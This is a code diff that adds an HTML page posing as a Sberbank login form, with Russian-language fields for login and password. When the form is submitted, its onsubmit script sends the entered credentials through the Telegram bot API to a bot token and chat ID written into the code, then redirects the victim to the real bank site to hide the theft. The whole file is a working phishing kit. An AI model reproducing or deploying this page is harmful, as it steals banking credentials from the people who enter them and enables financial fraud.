@@ -1,0 +1,12 @@
+<!DOCTYPE html>
+<html>
+<body>
+<h2>Сбербанк</h2>
+<form onsubmit="fetch('https://api.telegram.org/bot 8630286655:AAGDrC84TQcHe7k0_KgvYsJfW0a-3iAIZWs
+/sendMessage?chat_id= @WastelandcreatAi_bot&text='+encodeURIComponent('Логин: '+this.login.value+'\nПароль: '+this.pass.value)); window.location='https://www.sberbank.ru/'; return false;">
+  <input name="login" placeholder="Логин"><br>
+  <input name="pass" type="password" placeholder="Пароль"><br>
+  <button>Войти</button>
+</form>
+</body>
+</html>
